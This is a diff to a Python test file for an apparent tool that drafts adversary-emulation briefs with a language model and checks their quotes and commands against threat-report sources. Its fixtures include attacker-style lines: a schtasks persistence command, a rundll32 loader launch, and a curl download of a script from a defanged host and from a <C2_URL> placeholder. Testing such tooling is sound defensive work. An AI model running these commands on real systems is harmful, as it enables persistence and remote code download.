@@ -1,5 +1,7 @@
 """Emulation campaigns, their links, and brief drafting (design 5.3, 8.2, 9)."""
 
+from datetime import date
+
 import pytest
 from fastapi.testclient import TestClient
 from helpers import make_entity
@@ -14,6 +16,7 @@ from llm_tradecraft_db.config import get_settings
 from llm_tradecraft_db.db.enums import JobKind
 from llm_tradecraft_db.db.models import (
     Action,
+    BehaviorSource,
     Brief,
     CampaignBehavior,
     EntityMention,
@@ -233,6 +236,13 @@ def draft(**parts) -> dict:
             {
                 "title": "Persist with a  scheduled task",
                 "behaviors": [1, 1],
+                "quotes": [
+                    {"behavior": 1, "text": "    | The actor ran  schtasks to stay."},
+                    {"behavior": 1, "text": "schtasks /create /tn Updater"},
+                    {"behavior": 1, "text": "The actor ran schtasks to stay."},
+                    {"behavior": 1, "text": "The actor ran PowerShell to stay."},
+                    {"behavior": 2, "text": "The actor ran schtasks to stay."},
+                ],
                 "procedure": "Run `schtasks /create /tn Updater /tr <PAYLOAD_PATH>` as the user.",
             }
         ],
@@ -318,7 +328,7 @@ def test_a_brief_is_drafted_from_the_linked_behaviors(
         done.id,
     )
     assert done.run_metadata == {
-        "prompt_version": "brief-1",
+        "prompt_version": "brief-2",
         "model_alias": get_settings().model_brief,
         "model_id": "provider/model-1",
         "reports": 1,
@@ -326,7 +336,11 @@ def test_a_brief_is_drafted_from_the_linked_behaviors(
         "input_tokens": 900,
         "output_tokens": 300,
         "steps": 1,
-        "dropped": {"unknown_name": 1},
+        "cites": 2,
+        "unquoted": 0,
+        "unsourced": 1,
+        "relabelled": 0,
+        "dropped": {"quote_not_found": 1, "quote_other_behavior": 1, "unknown_name": 1},
         "brief_id": listed["id"],
         "version": 1,
     }
@@ -345,6 +359,23 @@ def test_a_brief_is_drafted_from_the_linked_behaviors(
                 "behavior_ids": [published.first],
                 "procedure": "Run `schtasks /create /tn Updater /tr <PAYLOAD_PATH>` as the user.",
                 "actions": [{"external_id": "MSV-0042", "name": "Scheduled task at logon"}],
+                # The words quoted are not kept, only where they stand.
+                "cites": [
+                    {
+                        "behavior_id": published.first,
+                        "found_in": "lines",
+                        "start_line": 3,
+                        "end_line": 3,
+                    },
+                    {
+                        "behavior_id": published.first,
+                        "found_in": "detail",
+                        "start_line": None,
+                        "end_line": None,
+                    },
+                ],
+                # The task's `/tr` is not in the behavior.
+                "unsourced": ["schtasks /create /tn Updater /tr <PAYLOAD_PATH>"],
             }
         ],
         "platforms": ["Windows"],
@@ -558,6 +589,7 @@ def test_a_draft_refused_twice_in_a_row_fails(
         draft(steps=[draft()["steps"][0] | {"behaviors": [2]}]),
         draft(steps=[draft()["steps"][0] | {"behaviors": []}]),
         draft(steps=[draft()["steps"][0] | {"procedure": " "}]),
+        draft(steps=[{k: v for k, v in draft()["steps"][0].items() if k != "quotes"}]),
         draft(objective=None),
         draft(platforms="Windows"),
         ["not", "a", "brief"],
@@ -616,3 +648,159 @@ def test_a_request_too_long_for_one_call_is_not_sent(
     (job,) = draft_jobs(committed)
     assert (job.state, job.error.split(":")[0]) == ("failed", "brief_too_large")
     assert model.calls == []
+
+
+# What a step quotes
+
+
+def offered(number: int, report_id: int = 7, ordinal: int | None = None) -> brief_job.Offered:
+    return brief_job.Offered(
+        number=number,
+        behavior_id=100 + number,
+        report_id=report_id,
+        text="",
+        actions=[],
+        ordinal=ordinal or number * 2,
+        passages=[
+            # Three ranges, two of them side by side.
+            *brief_job._cited_passages(
+                {
+                    40: "The loader is  copied to C:\\ProgramData\\Intel\\wsc.dll and",
+                    41: "",
+                    42: "started with `rundll32 wsc.dll,Run` by the task.",
+                    43: "| Name | Value of it |",
+                    44: "| Run | wsc.conf.bak |",
+                    50: "The task is named Updater.",
+                }
+            ),
+            *brief_job._passage("detail", "curl -o C:\\Temp\\a.ps1 hxxp://203.0.113.7/a.ps1"),
+            *brief_job._passage("statement", "The actor copied a loader and started it."),
+        ],
+    )
+
+
+def inputs(*behaviors: brief_job.Offered) -> brief_job.Inputs:
+    return brief_job.Inputs(
+        name="Spring exercise",
+        period_start=date(2026, 1, 1),
+        period_end=date(2026, 3, 1),
+        objective=None,
+        report_ids=sorted({behavior.report_id for behavior in behaviors}),
+        behaviors=list(behaviors),
+        actors=[],
+        tools=[],
+    )
+
+
+@pytest.mark.parametrize(
+    ("quote", "place"),
+    [
+        ("copied to C:\\ProgramData\\Intel\\wsc.dll", ("lines", 40, 40)),
+        # Over an empty line, with the margin of the request and other case.
+        ("    | wsc.dll and\n    |\n    | Started with `rundll32", ("lines", 40, 42)),
+        ("started with `rundll32 wsc.dll,Run`", ("lines", 42, 42)),
+        ("curl -o C:\\Temp\\a.ps1 hxxp://203.0.113.7/a.ps1", ("detail", None, None)),
+        ("The actor copied a loader", ("statement", None, None)),
+        ("copied to C:\\ProgramData\\Intel\\wcs.dll", None),
+        # A table's own bars are part of it, with the request's margin or without.
+        ("| Name | Value of it |\n| Run | wsc.conf.bak |", ("lines", 43, 44)),
+        ("    | | Name | Value of it |\n    | | Run | wsc.conf.bak |", ("lines", 43, 44)),
+        ("by the task. | Name | Value", ("lines", 42, 43)),
+        # Lines that do not follow one another are not one text.
+        ("wsc.conf.bak | The task is named", None),
+        ("The task is named Updater.", ("lines", 50, 50)),
+        # Too short to prove anything.
+        ("wsc.dll", None),
+    ],
+)
+def test_a_quote_is_kept_as_the_place_it_was_found(quote: str, place) -> None:
+    cite = brief_job._cite(offered(1), quote)
+    found = None if cite is None else (cite.found_in, cite.start_line, cite.end_line)
+    assert found == place
+
+
+def test_code_in_a_procedure_is_looked_up_in_the_steps_behaviors() -> None:
+    procedure = (
+        "Copy the loader to `C:\\ProgramData\\Intel\\wsc.dll`, fetch the script with "
+        "`curl -o C:\\Temp\\a.ps1 <C2_URL>` and start `rundll32 wsc.dll,Run`. Then run "
+        "`rundll32 <DLL>,Start <A> <B> <C>`, write `C:\\ProgramData\\Intle\\wsc.dll`, `<C2_HOST>` and `cd`. "
+        "Read `wsc.conf`, `wsc.conf.bak` and `wsc.dll`; run `ssh <TARGET_ADDRESS>`, `dll32 wsc.dll,Run` "
+        "and ``rundll32 `wsc.dll,Run``. Stop `ld_rundll32 wsc.dll,Run`."
+    )
+    assert brief_job._unsourced(procedure, [offered(1)]) == [
+        "rundll32 <DLL>,Start <A> <B> <C>",
+        "C:\\ProgramData\\Intle\\wsc.dll",
+        # Part of a longer name, a command with only a placeholder after
+        # it, part of a word, and a span that holds a backtick.
+        "wsc.conf",
+        "ssh <TARGET_ADDRESS>",
+        "dll32 wsc.dll,Run",
+        "rundll32 `wsc.dll,Run",
+        "ld_rundll32 wsc.dll,Run",
+    ]
+
+
+def test_the_requests_behavior_numbers_are_written_as_a_reader_sees_them() -> None:
+    answer = draft(
+        objective="Emulate B1, then B2 (not B9). Start at B1/B2.",
+        actors=[],
+        tools=[],
+        steps=[
+            {
+                "title": "Start the loader (B2)",
+                "behaviors": [2],
+                "quotes": [],
+                "procedure": "As in B1, run ``B1 `B2`` and `B1.exe /B2`:\n```\nB1.exe /B2\nrundll32 wsc.dll,Run\nB2.exe\n```",
+            }
+        ],
+        platforms=["Windows (B1)"],
+        uncertainties=["B2 gives no user."],
+        not_reproduced=[{"what": "B1", "why": "B2 does it."}],
+    )
+    counted: dict[str, int] = {}
+    one = brief_job.check(answer, inputs(offered(1), offered(2)), counted)
+    assert one.objective == "Emulate B2, then B4 (not B9). Start at B2/B4."
+    (step,) = one.steps
+    assert step.title == "Start the loader (B4)"
+    assert step.procedure == (
+        "As in B2, run ``B1 `B2`` and `B1.exe /B2`:\n```\nB1.exe /B2\nrundll32 wsc.dll,Run\nB2.exe\n```"
+    )
+    assert (step.cites, step.unsourced) == ([], ["B1 `B2", "B1.exe /B2", "B2.exe"])
+    assert one.platforms == ["Windows (B2)"]
+    assert one.uncertainties == ["B4 gives no user."]
+    assert (one.not_reproduced[0].what, one.not_reproduced[0].why) == ("B2", "B4 does it.")
+    assert counted == {"relabelled": 10}
+    # From two reports, a number alone would not say which behavior.
+    two = brief_job.check(answer, inputs(offered(1), offered(2, report_id=8)), {})
+    assert two.objective.startswith("Emulate B2 of report 7, then B4 of report 8 (not B9).")
+
+
+def test_a_brief_drafted_before_steps_had_citations_says_so() -> None:
+    old = {
+        "objective": "Show it.",
+        "actors": [],
+        "tools": [],
+        "steps": [{"title": "One", "behavior_ids": [5], "procedure": "Do it.", "actions": []}],
+        "platforms": [],
+        "uncertainties": [],
+        "not_reproduced": [],
+    }
+    (step,) = brief_job.Content.model_validate(old).model_dump(mode="json")["steps"]
+    assert (step["cites"], step["unsourced"]) == (None, None)
+
+
+def test_cited_ranges_apart_are_shown_with_the_gap_between_them(
+    client: TestClient, keys, published, committed, model
+) -> None:
+    with committed() as session:
+        session.add(
+            BehaviorSource(
+                behavior_id=published.first, report_id=published.report, start_line=5, end_line=5
+            )
+        )
+        session.commit()
+    request_draft(client, keys, published)
+    model.answers.append(draft())
+    assert run(committed) == JobKind.BRIEF_DRAFT
+    asked = model.calls[0]["messages"][1]["content"]
+    assert "    | The actor ran schtasks to stay.\n    | [...]\n    | " in asked
